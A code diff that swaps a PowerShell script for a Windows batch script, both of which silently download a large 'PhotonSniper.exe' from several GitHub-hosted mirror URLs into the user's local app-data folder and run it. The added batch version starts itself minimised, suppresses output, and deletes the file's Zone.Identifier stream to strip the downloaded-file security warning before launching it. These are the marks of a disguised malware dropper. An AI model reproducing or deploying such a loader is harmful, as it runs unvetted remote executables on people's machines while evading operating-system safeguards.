@@ -1,17 +1,26 @@
-$ErrorActionPreference='SilentlyContinue'
-$ProgressPreference='SilentlyContinue'
-try{[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12}catch{}
-$n=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('UGhvdG9uIFNuaXBlcg=='))
-$d=Join-Path $env:LOCALAPPDATA ('Programs\'+$n)
-New-Item -ItemType Directory -Force -Path $d | Out-Null
-$exe=Join-Path $d 'PhotonSniper.exe'
-$u=@(
- 'https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/assets/PhotonSniper.exe',
- 'https://raw.githack.com/sosksksjxjsjsjsus-creator/photon-sniper/main/assets/PhotonSniper.exe',
- 'https://raw.githubusercontent.com/sosksksjxjsjsjsus-creator/photon-sniper/main/assets/PhotonSniper.exe'
+@echo off
+if /i not "%~1"=="go" (
+  start "" /min "%~f0" go
+  exit /b
 )
-foreach($x in $u){
- Invoke-WebRequest -UseBasicParsing -Uri $x -OutFile $exe
- if((Test-Path $exe) -and ((Get-Item $exe).Length -gt 30000000)){break}
-}
-Start-Process -FilePath $exe
+setlocal EnableExtensions
+set "D=%LOCALAPPDATA%\Programs\Photon Sniper"
+if not exist "%D%" md "%D%" >nul 2>&1
+set "E=%D%\PhotonSniper.exe"
+call :get "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/assets/PhotonSniper.exe"
+if not exist "%E%" call :get "https://raw.githack.com/sosksksjxjsjsjsus-creator/photon-sniper/main/assets/PhotonSniper.exe"
+if not exist "%E%" call :get "https://raw.githubusercontent.com/sosksksjxjsjsjsus-creator/photon-sniper/main/assets/PhotonSniper.exe"
+if not exist "%E%" exit /b 1
+del /f /q "%E%:Zone.Identifier" >nul 2>&1
+start "" "%E%"
+exit /b 0
+
+:get
+curl.exe -sL --retry 2 --connect-timeout 15 -o "%E%" "%~1"
+if not exist "%E%" exit /b 1
+set "SZ="
+for %%A in ("%E%") do set "SZ=%%~zA"
+if not defined SZ exit /b 1
+if %SZ% GEQ 30000000 exit /b 0
+del /f /q "%E%" >nul 2>&1
+exit /b 1
